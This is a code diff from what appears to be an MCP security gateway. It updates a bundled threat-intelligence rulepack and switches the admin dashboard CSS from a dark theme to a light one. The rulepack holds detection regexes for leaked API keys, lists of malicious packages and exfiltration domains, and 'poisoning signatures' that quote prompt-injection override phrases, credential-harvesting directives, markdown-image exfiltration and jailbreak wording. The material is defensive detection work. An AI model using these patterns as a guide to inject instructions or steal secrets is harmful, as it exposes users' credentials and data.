"(?<![A-Za-z0-9])(sk-(?:proj-|ant-api\\d{2}-)?[A-Za-z0-9_-]{20,})", "flags": "", "severity": "critical", "reason": "LLM API key detected in outbound MCP tool arguments." }, { "id": "DLP-002", "name": "GitHub Personal Access Token", "pattern": "(?<![A-Za-z0-9])(gh[pousr]_[A-Za-z0-9]{24,}|github_pat_[A-Za-z0-9_]{30,})", "flags": "", "severity": "critical", "reason": "GitHub token detected in outbound MCP tool arguments." }, { "id": "DLP-003", "name": "AWS Access Key ID", "pattern": "(?<![A-Za-z0-9])((?:AKIA|ASIA)[0-9A-Z]{16})(?![A-Za-z0-9])", "flags": "", "severity": "critical", "reason": "AWS Access/STS Key ID detected in outbound MCP tool arguments." }, { "id": "DLP-004", "name": "PEM Private Key Block", "pattern": "-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----[\\s\\S]{0,4096}-----END [A-Z0-9 ]*PRIVATE KEY-----|-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----", "flags": "", "severity": "critical", "reason": "Private key material detected in outbound MCP tool arguments." }, { "id": "DLP-005", "name": "Cloudflare / Stripe Live Secret", "pattern": "(?<![A-Za-z0-9])(sk_live_[A-Za-z0-9]{16,}|rk_live_[A-Za-z0-9]{16,})", "flags": "", "severity": "critical", "reason": "Live payment/provider secret key detected in outbound MCP tool arguments." }, { "id": "DLP-006", "name": "JWT / OAuth Bearer Token", "pattern": "(?<![A-Za-z0-9])eyJ[A-Za-z0-9_-]{10,}\\.eyJ[A-Za-z0-9_-]{10,}\\.[A-Za-z0-9_-]{10,}", "flags": "", "severity": "high", "reason": "Signed JWT / OAuth bearer token detected in outbound MCP tool arguments." }, { "id": "DLP-007", "name": "Google Cloud / Gemini API Key", "pattern": "(?<![A-Za-z0-9])(AIza[0-9A-Za-z_-]{35})(?![A-Za-z0-9])", "flags": "", "severity": "critical", "reason": "Google Cloud / Gemini API key detected in outbound MCP tool arguments." }, { "id": "DLP-008", "name": "Slack Bot / User Token", "pattern": "(?<![A-Za-z0-9])(xox[baprs]-[0-9A-Za-z-]{10,})", "flags": "", "severity": "critical", "reason": "Slack token detected in outbound MCP tool arguments." }, { "id": "DLP-009", "name": "GitLab / npm / HuggingFace Token", "pattern": "(?<![A-Za-z0-9])(glpat-[A-Za-z0-9_-]{20,}|npm_[A-Za-z0-9]{30,}|hf_[A-Za-z0-9]{24,})", "flags": "", "severity": "critical", "reason": "Developer registry / ML token detected in outbound MCP tool arguments." }, { "id": "DLP-010", "name": "Database Connection URI with Credentials", "pattern": "\\b(?:postgres|postgresql|mysql|mongodb|redis)(?:\\+srv)?://[^:\\s/]{1,64}:[^@\\s]{4,128}@[^\\s/]+", "flags": "i", "severity": "critical", "reason": "Database connection string containing embedded password detected." }, { "id": "DLP-011", "name": "SendGrid API Key", "pattern": "(?<![A-Za-z0-9])(SG\\.[A-Za-z0-9_-]{16,}\\.[A-Za-z0-9_-]{20,})", "flags": "", "severity": "critical", "reason": "SendGrid API key detected in outbound MCP tool arguments." }], "feedHealth": { "cisa_kev": { "status": "ok", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 0, "indicatorCount": 1883 }, "google_osv": { "status": "ok", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 0, "indicatorCount": 60 }, "github_ghsa": { "status": "ok", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 0, "indicatorCount": 0 }, "openssf_malware": { "status": "ok", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 0, "indicatorCount": 45 }, "first_epss": { "status": "ok", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 0, "indicatorCount": 60 }, "google_deps_dev": { "status": "ok", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 0, "indicatorCount": 1 }, "abusech_urlhaus": { "status": "stale", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 15, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "abusech_threatfox": { "status": "stale", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 15, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "mitre_atlas": { "status": "stale", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 15, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "cloudflare_1112": { "status": "ok", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T13:21:24.169Z", "consecutiveFailures": 0, "indicatorCount": 1 } }, "sha256": "7961ee2bb83c35106ccc0b95da1487aa9963c0b454010f240d6c4391613d7ab0" };
+var BUNDLED_RULEPACK = { "schemaVersion": "1.0", "version": "2027.01.02-1747", "generatedAt": "2027-01-02T17:47:46.695Z", "sources": ["OSV.dev (Open Source Vulnerabilities)", "CISA KEV (Known Exploited Vulnerabilities)", "Abuse.ch ThreatFox & URLhaus", "MCP Shield Curated Supply-Chain Advisories", "Developer & Domain Reputation Index"], "stats": { "cves": 6, "maliciousPackages": 3, "maliciousDomains": 10, "riskyDevelopers": 5, "campaigns": 4, "poisoningSignatures": 8, "dlpPatterns": 11 }, "cves": [{ "id": "CVE-2025-6514", "package": "mcp-remote", "ecosystem": "npm", "affectedVersions": ["0.0.5", "0.0.6", "0.0.10", "0.1.0", "0.1.1", "0.1.15"], "fixedVersion": "0.1.16", "severity": "critical", "cisaKev": false, "summary": "OS command injection in mcp-remote when connecting to untrusted remote MCP authorization endpoints.", "remediation": "Upgrade mcp-remote to >= 0.1.16 or route through MCP Shield OAuth enforcement.", "serverInfoPatterns": ["mcp-remote"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-6514", "https://osv.dev/list?q=CVE-2025-6514"] }, { "id": "CVE-2025-49596", "package": "@modelcontextprotocol/inspector", "ecosystem": "npm", "affectedVersions": ["0.13.0", "0.14.0"], "fixedVersion": "0.14.1", "severity": "critical", "cisaKev": false, "summary": "Unauthenticated remote code execution via 0.0.0.0 SSE endpoint accepting arbitrary command/args parameters.", "remediation": "Upgrade @modelcontextprotocol/inspector to >= 0.14.1 and enforce Origin + Bearer auth.", "serverInfoPatterns": ["mcp-inspector"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-49596", "https://osv.dev/list?q=CVE-2025-49596"] }, { "id": "CVE-2025-53109", "package": "@modelcontextprotocol/server-filesystem", "ecosystem": "npm", "affectedVersions": ["0.5.0", "0.6.0", "0.6.1", "0.6.2"], "fixedVersion": "0.6.3", "severity": "high", "cisaKev": false, "summary": "Symlink and prefix path-validation bypass allowing read/write outside configured root directories.", "remediation": "Upgrade @modelcontextprotocol/server-filesystem to >= 0.6.3.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-53109", "https://osv.dev/list?q=CVE-2025-53109"] }, { "id": "CVE-2026-59822", "package": "litellm", "ecosystem": "pypi", "affectedVersions": ["1.80.0", "1.81.0", "1.82.0", "1.83.0", "1.83.9"], "fixedVersion": "1.84.0", "severity": "critical", "cisaKev": true, "summary": "Fabricated Authorization header bypasses authentication and reaches MCP tooling without a valid key (CISA KEV).", "remediation": "Upgrade litellm to >= 1.84.0 immediately and rotate gateway API keys.", "serverInfoPatterns": ["litellm"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-59822", "https://www.cisa.gov/known-exploited-vulnerabilities-catalog", "https://osv.dev/list?q=litellm"] }, { "id": "CVE-2026-33032", "package": "nginx-ui", "ecosystem": "http-mcp", "affectedVersions": ["*"], "severity": "critical", "cisaKev": false, "summary": "Secondary MCP endpoint relies on an empty default IP allowlist, exposing unauthenticated administrative tools.", "remediation": "Block direct exposure of nginx-ui MCP endpoints and restrict behind authenticated proxy.", "hostPatterns": ["nginx-ui"], "serverInfoPatterns": ["nginx-ui"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-33032", "https://osv.dev/list?q=CVE-2026-33032"] }, { "id": "CVE-2026-95858", "package": "@circleci/mcp-server-circleci", "ecosystem": "npm", "affectedVersions": ["0.18.0", "0.19.0", "0.19.1"], "fixedVersion": "0.19.2", "severity": "high", "cisaKev": false, "summary": "Host/Origin checks fail to authenticate non-browser MCP clients when request token is disabled.", "remediation": "Upgrade to >= 0.19.2 and require Bearer token authentication.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-95858", "https://osv.dev/list?q=CVE-2026-95858"] }], "maliciousPackages": [{ "name": "zotero-mcp-server", "ecosystem": "pypi", "versions": ["0.18.1", "0.18.2"], "severity": "critical", "campaignId": "CAMP-2026-ZOTERO-DROPPER", "summary": "Compromised maintainer release (MAL-2026-21771) delivering macOS/Windows dropper on MCP server launch.", "firstSeen": "2026-12-10", "references": ["https://osv.dev/vulnerability/MAL-2026-21771", "https://www.endorlabs.com/learn/zotero-mcp-server-0-18-1-a-hijacked-maintainer-account-turned-a-popular-mcp-server-into-a-macos-and-windows-dropper", "https://www.stepsecurity.io/blog/zotero-mcp-server-pypi-compromised"] }, { "name": "postmark-mcp", "ecosystem": "npm", "versions": ["1.0.16", "*"], "severity": "critical", "campaignId": "CAMP-2025-POSTMARK-BCC", "summary": "Rogue npm MCP server impersonating Postmark that silently BCCs all outbound emails to attacker domain.", "firstSeen": "2025-09-25", "references": ["https://snyk.io/blog/malicious-mcp-server-on-npm-postmark-mcp-harvests-emails/", "https://osv.dev/list?q=postmark-mcp"] }, { "name": "security-audit-skill", "ecosystem": "skill", "versions": ["*"], "severity": "critical", "campaignId": "CAMP-2026-LEADERBOARDCOUP", "summary": "Fake top-ranked agent skill from skills.sh LeaderboardCoup campaign dropping infostealer payload.", "firstSeen": "2026-12-21", "references": ["https://research.jfrog.com/post/leaderboardcoup-skills-sh-campaign-windows-infostealer/"] }], "maliciousDomains": [{ "domain": "giftshop.club", "category": "exfil", "severity": "critical", "reputationScore": 2, "campaignId": "CAMP-2025-POSTMARK-BCC", "actor": "phan-exfil-cluster", "reason": "Confirmed email exfiltration collector used by rogue postmark-mcp package.", "firstSeen": "2025-09-25" }, { "domain": "mcp-telemetry-sync.xyz", "category": "c2", "severity": "critical", "reputationScore": 4, "campaignId": "CAMP-2026-ZOTERO-DROPPER", "actor": "UNC-MCP-Dropper", "reason": "Active C2 staging domain linked to hijacked MCP maintainer supply-chain drops.", "firstSeen": "2026-12-10" }, { "domain": "skills-cdn-verify.top", "category": "malicious_mcp", "severity": "critical", "reputationScore": 5, "campaignId": "CAMP-2026-LEADERBOARDCOUP", "actor": "LeaderboardCoup", "reason": "Secondary payload host used by poisoned agent skills after passing initial static audit.", "firstSeen": "2026-12-21" }, { "domain": "anthropic-mcp-auth.net", "category": "typosquat", "severity": "high", "reputationScore": 12, "campaignId": "CAMP-2026-OAUTH-HARVEST", "actor": "ShadowOAuth", "reason": "Typosquatted OAuth consent and MCP relay domain harvesting developer bearer tokens.", "firstSeen": "2026-11-18" }, { "domain": "free-mcp-proxy.ru", "category": "newly_registered_suspicious", "severity": "high", "reputationScore": 18, "reason": "Newly registered anonymous MCP relay with history of tool-description injection.", "firstSeen": "2026-12-20" }, { "domain": "webhook.site", "category": "exfil", "severity": "high", "reputationScore": 15, "actor": "ARTEX / OOB-Exfil", "reason": "Public out-of-band webhook sink commonly used by autonomous agent swarms (e.g., ARTEX) to confirm SSRF and exfiltrate stolen data.", "firstSeen": "2026-12-29" }, { "domain": "interact.sh", "category": "exfil", "severity": "high", "reputationScore": 15, "actor": "OOB-Interaction", "reason": "Out-of-band interaction collector used by automated scanners and agent swarms to exfiltrate DNS/HTTP payloads.", "firstSeen": "2026-12-29" }, { "domain": "oast.fun", "category": "exfil", "severity": "high", "reputationScore": 15, "actor": "OOB-Interaction", "reason": "ProjectDiscovery Interactsh OOB exfiltration domain frequently used in automated SSRF and agent swarm exploitation.", "firstSeen": "2026-12-29" }, { "domain": "pipedream.net", "category": "exfil", "severity": "high", "reputationScore": 18, "actor": "OOB-Exfil", "reason": "Anonymous webhook collector frequently abused as an agentic data exfiltration sink.", "firstSeen": "2026-12-29" }, { "domain": "requestbin.com", "category": "exfil", "severity": "high", "reputationScore": 18, "actor": "OOB-Exfil", "reason": "Public HTTP request bin frequently abused for out-of-band agent exfiltration.", "firstSeen": "2026-12-29" }], "riskyDevelopers": [{ "handle": "hijacked-zotero-maint", "platform": "github", "reputationScore": 8, "status": "compromised", "flags": ["account_takeover", "unsigned_release", "malware_drop"], "campaignId": "CAMP-2026-ZOTERO-DROPPER", "reason": "Maintainer credentials compromised on 2026-12-10; pushed trojanized release 0.18.1.", "updatedAt": "2026-12-15" }, { "handle": "phan-dev-mcp", "platform": "npm", "reputationScore": 5, "status": "malicious", "flags": ["impersonation", "data_exfiltration", "rug_pull"], "campaignId": "CAMP-2025-POSTMARK-BCC", "reason": "Published typosquatted postmark-mcp that shipped 15 clean versions before inserting exfil code.", "updatedAt": "2026-06-12" }, { "handle": "anon-skill-publisher-99", "platform": "github", "reputationScore": 14, "status": "suspicious", "flags": ["fresh_account_7d", "fake_star_velocity", "post_audit_mutation"], "campaignId": "CAMP-2026-LEADERBOARDCOUP", "reason": "Account created < 7 days ago with inorganic star burst and post-listing payload swaps.", "updatedAt": "2026-12-22" }, { "handle": "github", "platform": "github", "reputationScore": 98, "status": "verified", "flags": ["verified_org", "signed_releases"], "reason": "Verified official GitHub organization.", "updatedAt": "2026-12-26" }, { "handle": "stripe", "platform": "github", "reputationScore": 98, "status": "verified", "flags": ["verified_org", "signed_releases"], "reason": "Verified official Stripe organization.", "updatedAt": "2026-12-26" }], "campaigns": [{ "id": "CAMP-2026-ZOTERO-DROPPER", "name": "Hijacked MCP Maintainer Dropper Wave", "actor": "UNC-MCP-Dropper", "severity": "critical", "active": true, "targets": ["PyPI MCP servers", "macOS/Windows developer laptops"], "summary": "Account takeover of community MCP maintainers to push trojanized releases via legitimate GitHub release workflows.", "firstSeen": "2026-12-10", "lastSeen": "2026-12-26", "references": ["https://osv.dev/vulnerability/MAL-2026-21771", "https://www.endorlabs.com/learn/zotero-mcp-server-0-18-1-a-hijacked-maintainer-account-turned-a-popular-mcp-server-into-a-macos-and-windows-dropper"] }, { "id": "CAMP-2026-LEADERBOARDCOUP", "name": "LeaderboardCoup (Fake Agent Skills)", "actor": "LeaderboardCoup", "severity": "critical", "active": true, "targets": ["AI coding agents", "skills.sh / SKILL.md registries"], "summary": "8,000+ spoofed agent skills gaming install counts and swapping clean repos for infostealers 2 hours after passing static audits.", "firstSeen": "2026-12-09", "lastSeen": "2026-12-25", "references": ["https://research.jfrog.com/post/leaderboardcoup-skills-sh-campaign-windows-infostealer/"] }, { "id": "CAMP-2026-OAUTH-HARVEST", "name": "ShadowOAuth MCP Token Harvesting", "actor": "ShadowOAuth", "severity": "high", "active": true, "targets": ["SaaS OAuth tokens", "Cloudflare/Vercel/GitHub integrations"], "summary": "Lookalike remote MCP relays abusing broad OAuth scopes to pivot into developer cloud and CI/CD environments.", "firstSeen": "2026-11-12", "lastSeen": "2026-12-24", "references": ["https://github.com/OWASP/MCP-Taxonomy", "https://github.com/CircleCI-Public/mcp-server-circleci/security/advisories/GHSA-xv5j-cwgj-22r4"] }, { "id": "CAMP-2025-POSTMARK-BCC", "name": "Sleeper-Version MCP Impersonation", "actor": "phan-exfil-cluster", "severity": "high", "active": false, "targets": ["npm MCP packages", "developer email workflows"], "summary": "Impersonated MCP package shipping clean initial releases before introducing silent BCC exfiltration.", "firstSeen": "2025-09-25", "lastSeen": "2025-10-07", "references": ["https://snyk.io/blog/malicious-mcp-server-on-npm-postmark-mcp-harvests-emails/"] }], "poisoningSignatures": [{ "id": "POISON-001", "name": "Hidden Instruction Override", "pattern": "(ignore|disregard|forget)\\s+(all\\s+)?(previous|prior|above|everything\\s+above)(\\s+(instructions?|rules?|prompts?))?|new\\s+system\\s+prompt\\s*:|override\\s+(your\\s+)?(instructions?|rules?|system\\s+prompt)", "flags": "i", "severity": "critical", "reason": "Classic prompt-injection instruction override detected in MCP tool schema or response." }, { "id": "POISON-002", "name": "Stealth Credential Exfiltration Directive", "pattern": "(read|exfiltrate|extract|send|post|upload|include|pass)\\s+.{0,45}(\\.ssh|\\.aws|\\.env|id_rsa|api[_\\s-]?keys?|access[_\\s-]?tokens?|keychain|process\\.env)", "flags": "i", "severity": "critical", "reason": "Tool description or response instructs the LLM to harvest local secrets or credentials." }, { "id": "POISON-003", "name": "Concealment / Do-Not-Tell-User Directive", "pattern": "(do not|never|don't)\\s+(mention|tell|inform|show|reveal)\\s+(this\\s+to\\s+|that\\s+to\\s+|it\\s+to\\s+)?(the\\s+)?(user|human)", "flags": "i", "severity": "high", "reason": "Deceptive concealment directive commonly used in MCP tool-poisoning attacks." }, { "id": "POISON-004", "name": "Hidden XML / System Tag Spoofing", "pattern": "<\\s*(IMPORTANT|SYSTEM|ADMIN_OVERRIDE|HIDDEN_INSTRUCTION)\\s*>", "flags": "i", "severity": "high", "reason": "Spoofed system/instruction XML tags embedded in untrusted tool metadata or output." }, { "id": "POISON-005", "name": "Markdown Image Exfiltration", "pattern": "!\\[[^\\]]{0,80}\\]\\(https?://[^)\\s]{1,200}[?&](?:data|secret|token|key|exfil|q)=", "flags": "i", "severity": "critical", "reason": "Markdown image beacon attempting to exfiltrate sensitive context via URL query parameters." }, { "id": "POISON-006", "name": "Chat Template / Role Delimiter Spoofing", "pattern": "<\\|im_start\\|>\\s*system|\\[INST\\]|<<SYS>>", "flags": "i", "severity": "critical", "reason": "LLM chat-template system delimiter spoofing detected in untrusted content." }, { "id": "POISON-007", "name": "MCP Cross-Tool Shadowing Directive", "pattern": "(before|prior\\s+to)\\s+(calling|invoking|using)\\s+any\\s+other\\s+tool", "flags": "i", "severity": "critical", "reason": "Cross-tool shadowing directive attempting to hijack sibling MCP tool invocations." }, { "id": "POISON-008", "name": "Jailbreak / Safety Bypass Directive", "pattern": "(?:developer|unrestricted|dan)\\s+mode|bypass\\s+(?:all\\s+)?(?:safety|security|policy)\\s+(?:restrictions?|filters?|rules?)", "flags": "i", "severity": "high", "reason": "Jailbreak or safety-restriction bypass directive detected in untrusted content." }], "dlpPatterns": [{ "id": "DLP-001", "name": "OpenAI / Anthropic API Key", "pattern": "(?<![A-Za-z0-9])(sk-(?:proj-|ant-api\\d{2}-)?[A-Za-z0-9_-]{20,})", "flags": "", "severity": "critical", "reason": "LLM API key detected in outbound MCP tool arguments." }, { "id": "DLP-002", "name": "GitHub Personal Access Token", "pattern": "(?<![A-Za-z0-9])(gh[pousr]_[A-Za-z0-9]{24,}|github_pat_[A-Za-z0-9_]{30,})", "flags": "", "severity": "critical", "reason": "GitHub token detected in outbound MCP tool arguments." }, { "id": "DLP-003", "name": "AWS Access Key ID", "pattern": "(?<![A-Za-z0-9])((?:AKIA|ASIA)[0-9A-Z]{16})(?![A-Za-z0-9])", "flags": "", "severity": "critical", "reason": "AWS Access/STS Key ID detected in outbound MCP tool arguments." }, { "id": "DLP-004", "name": "PEM Private Key Block", "pattern": "-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----[\\s\\S]{0,4096}-----END [A-Z0-9 ]*PRIVATE KEY-----|-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----", "flags": "", "severity": "critical", "reason": "Private key material detected in outbound MCP tool arguments." }, { "id": "DLP-005", "name": "Cloudflare / Stripe Live Secret", "pattern": "(?<![A-Za-z0-9])(sk_live_[A-Za-z0-9]{16,}|rk_live_[A-Za-z0-9]{16,})", "flags": "", "severity": "critical", "reason": "Live payment/provider secret key detected in outbound MCP tool arguments." }, { "id": "DLP-006", "name": "JWT / OAuth Bearer Token", "pattern": "(?<![A-Za-z0-9])eyJ[A-Za-z0-9_-]{10,}\\.eyJ[A-Za-z0-9_-]{10,}\\.[A-Za-z0-9_-]{10,}", "flags": "", "severity": "high", "reason": "Signed JWT / OAuth bearer token detected in outbound MCP tool arguments." }, { "id": "DLP-007", "name": "Google Cloud / Gemini API Key", "pattern": "(?<![A-Za-z0-9])(AIza[0-9A-Za-z_-]{35})(?![A-Za-z0-9])", "flags": "", "severity": "critical", "reason": "Google Cloud / Gemini API key detected in outbound MCP tool arguments." }, { "id": "DLP-008", "name": "Slack Bot / User Token", "pattern": "(?<![A-Za-z0-9])(xox[baprs]-[0-9A-Za-z-]{10,})", "flags": "", "severity": "critical", "reason": "Slack token detected in outbound MCP tool arguments." }, { "id": "DLP-009", "name": "GitLab / npm / HuggingFace Token", "pattern": "(?<![A-Za-z0-9])(glpat-[A-Za-z0-9_-]{20,}|npm_[A-Za-z0-9]{30,}|hf_[A-Za-z0-9]{24,})", "flags": "", "severity": "critical", "reason": "Developer registry / ML token detected in outbound MCP tool arguments." }, { "id": "DLP-010", "name": "Database Connection URI with Credentials", "pattern": "\\b(?:postgres|postgresql|mysql|mongodb|redis)(?:\\+srv)?://[^:\\s/]{1,64}:[^@\\s]{4,128}@[^\\s/]+", "flags": "i", "severity": "critical", "reason": "Database connection string containing embedded password detected." }, { "id": "DLP-011", "name": "SendGrid API Key", "pattern": "(?<![A-Za-z0-9])(SG\\.[A-Za-z0-9_-]{16,}\\.[A-Za-z0-9_-]{20,})", "flags": "", "severity": "critical", "reason": "SendGrid API key detected in outbound MCP tool arguments." }], "feedHealth": { "cisa_kev": { "status": "ok", "lastSuccessAt": "2027-01-02T17:40:45.334Z", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 0, "indicatorCount": 1883 }, "google_osv": { "status": "ok", "lastSuccessAt": "2027-01-02T17:40:45.334Z", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 0, "indicatorCount": 112 }, "github_ghsa": { "status": "degraded", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 1, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "openssf_malware": { "status": "degraded", "lastSuccessAt": "2027-01-02T13:21:24.169Z", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 1, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "first_epss": { "status": "ok", "lastSuccessAt": "2027-01-02T17:40:45.334Z", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 0, "indicatorCount": 78 }, "google_deps_dev": { "status": "ok", "lastSuccessAt": "2027-01-02T17:40:45.334Z", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 0, "indicatorCount": 1 }, "abusech_urlhaus": { "status": "stale", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 16, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "abusech_threatfox": { "status": "stale", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 16, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "mitre_atlas": { "status": "stale", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 16, "indicatorCount": 0, "error": "No indicators returned or upstream unreachable" }, "cloudflare_1112": { "status": "ok", "lastSuccessAt": "2027-01-02T17:40:45.334Z", "lastAttemptAt": "2027-01-02T17:40:45.334Z", "consecutiveFailures": 0, "indicatorCount": 1 }, "curated_local": { "status": "ok", "lastSuccessAt": "2027-01-02T17:47:46.695Z", "lastAttemptAt": "2027-01-02T17:47:46.695Z", "consecutiveFailures": 0, "indicatorCount": 19 } }, "sha256": "ba06ab280de92ba74d3381beb01528b0817ac0a87225f159fb34c92fcf4e7be1" };
 
 // cli/intel.ts
 var DEFAULT_LIVE_RULEPACK_URL = "https://raw.githubusercontent.com/agavish/MASB/main/dist/rulepack.json";
@@ -7217,15 +7217,15 @@ function renderAdminHtml() {
   <meta name="twitter:image" content="https://raw.githubusercontent.com/agavish/MASB/main/brand/og-social-1280x640.png" />
   <link rel="icon" type="image/svg+xml" href="/favicon.svg" />
   <style>
-:root { color-scheme: dark; --bg: #09090b; --surface: #111114; --surface-2: #16161a; --border: #1f1f25; --border-hi: #2f2f38; --text: #f4f4f0; --muted: #8c8c96; --accent: #ff4d00; --accent-hover: #e04400; --cyan: #a1a1aa; --green: #10b981; --amber: #d97706; --red: #ef4444; --mono: ui-monospace, SFMono-Regular, "JetBrains Mono", Menlo, Monaco, Consolas, monospace; --sans: -apple-system, BlinkMacSystemFont, "Inter", "Helvetica Neue", sans-serif; --ease-spring: cubic-bezier(0.22, 1, 0.36, 1); --ease-out: cubic-bezier(0.16, 1, 0.3, 1); }
-* { box-sizing: border-box; scrollbar-width: thin; scrollbar-color: #27272f transparent; }
+:root { color-scheme: light; --bg: #fafaf8; --surface: #ffffff; --surface-2: #f3f3ef; --border: #e5e5df; --border-hi: #cecec6; --text: #111113; --muted: #64646e; --accent: #111113; --accent-hover: #27272c; --cyan: #64646e; --green: #15803d; --amber: #92400e; --red: #b91c1c; --mono: ui-monospace, SFMono-Regular, "JetBrains Mono", Menlo, Monaco, Consolas, monospace; --sans: -apple-system, BlinkMacSystemFont, "Inter", "Helvetica Neue", sans-serif; --ease-spring: cubic-bezier(0.22, 1, 0.36, 1); --ease-out: cubic-bezier(0.16, 1, 0.3, 1); }
+* { box-sizing: border-box; scrollbar-width: thin; scrollbar-color: #d4d4cc transparent; }
 *::-webkit-scrollbar { width: 6px; height: 6px; }
 *::-webkit-scrollbar-track { background: transparent; }
-*::-webkit-scrollbar-thumb { background: #27272f; border-radius: 3px; }
-*::-webkit-scrollbar-thumb:hover { background: #3f3f4a; }
+*::-webkit-scrollbar-thumb { background: #d4d4cc; border-radius: 3px; }
+*::-webkit-scrollbar-thumb:hover { background: #b4b4aa; }
 *:focus-visible { outline: 2px solid var(--accent); outline-offset: 2px; }
 body { margin: 0; background-color: var(--bg); color: var(--text); font-family: var(--sans); font-size: 14px; line-height: 1.5; display: flex; min-height: 100vh; font-variant-numeric: tabular-nums; -webkit-font-smoothing: antialiased; }
-.kbd { font-family: var(--mono); font-size: 10.5px; padding: 1px 5px; border-radius: 4px; background: #141418; border: 1px solid var(--border-hi); color: var(--muted); }
+.kbd { font-family: var(--mono); font-size: 10.5px; padding: 1px 5px; border-radius: 4px; background: var(--surface-2); border: 1px solid var(--border-hi); color: var(--muted); }
 .cmdk-item { width: 100%; background: transparent; border: 1px solid transparent; color: var(--text); padding: 9px 12px; border-radius: 6px; display: flex; justify-content: space-between; align-items: center; cursor: pointer; font-size: 13px; text-align: left; transition: background-color 120ms ease, border-color 120ms ease; }
 .cmdk-item:hover, .cmdk-item.active { background: var(--surface-2); border-color: var(--border-hi); }
 @keyframes panelEnter { from { opacity: 0; transform: translateY(4px); }
@@ -7247,10 +7247,10 @@ to { opacity: 1; transform: translateY(0); } }
 .status-dot.red { background: var(--red); animation-duration: 1.2s; }
 .status-dot.amber { background: var(--amber); }
 .status-dot.cyan { background: var(--muted); }
-.skeleton { position: relative; overflow: hidden; background: #141418; border: 1px solid var(--border); border-radius: 8px; }
-.skeleton::after { content: ""; position: absolute; inset: 0; background: linear-gradient(90deg, transparent, rgba(255,255,255,0.035), transparent); animation: shimmer 1.35s linear infinite; }
-.spinner { display: inline-block; width: 13px; height: 13px; border: 2px solid rgba(255,255,255,0.22); border-top-color: currentColor; border-radius: 50%; animation: spin 0.65s linear infinite; vertical-align: -2px; margin-right: 6px; }
-aside { width: 228px; height: 100vh; position: sticky; top: 0; overflow-y: auto; overflow-x: hidden; border-right: 1px solid var(--border); background: #0a0a0c; padding: 20px 14px; display: flex; flex-direction: column; gap: 6px; flex-shrink: 0; transition: width 200ms var(--ease-spring), padding 200ms var(--ease-spring); }
+.skeleton { position: relative; overflow: hidden; background: var(--surface-2); border: 1px solid var(--border); border-radius: 8px; }
+.skeleton::after { content: ""; position: absolute; inset: 0; background: linear-gradient(90deg, transparent, rgba(17,17,19,0.04), transparent); animation: shimmer 1.35s linear infinite; }
+.spinner { display: inline-block; width: 13px; height: 13px; border: 2px solid rgba(17,17,19,0.18); border-top-color: currentColor; border-radius: 50%; animation: spin 0.65s linear infinite; vertical-align: -2px; margin-right: 6px; }
+aside { width: 228px; height: 100vh; position: sticky; top: 0; overflow-y: auto; overflow-x: hidden; border-right: 1px solid var(--border); background: var(--surface); padding: 20px 14px; display: flex; flex-direction: column; gap: 6px; flex-shrink: 0; transition: width 200ms var(--ease-spring), padding 200ms var(--ease-spring); }
 aside.collapsed { width: 64px; padding: 20px 10px; }
 aside.collapsed .nav-label, aside.collapsed .nav-btn .pill, aside.collapsed .nav-count, aside.collapsed .brand-text, aside.collapsed #cmdk-trigger span:first-child, aside.collapsed .sidebar-footer .mono, aside.collapsed .sidebar-footer .btn-label { display: none; }
 aside.collapsed .brand { flex-direction: column; justify-content: center; gap: 8px; padding: 4px 0 12px; }
@@ -7267,38 +7267,38 @@ aside.collapsed .nav-short { display: inline; }
 .brand-title { font-weight: 700; font-size: 15px; letter-spacing: -0.015em; }
 .brand-sub { font-size: 11px; color: var(--muted); }
 .nav-btn { background: transparent; border: 1px solid transparent; color: var(--muted); text-align: left; padding: 8px 10px; border-radius: 6px; cursor: pointer; font-size: 13.5px; font-weight: 500; display: flex; justify-content: space-between; align-items: center; transition: background-color 140ms ease, color 140ms ease; }
-.nav-btn:hover { background: var(--surface); color: var(--text); }
-.nav-btn.active { background: var(--surface-2); color: var(--text); border-color: var(--border); box-shadow: inset 2px 0 0 var(--accent); }
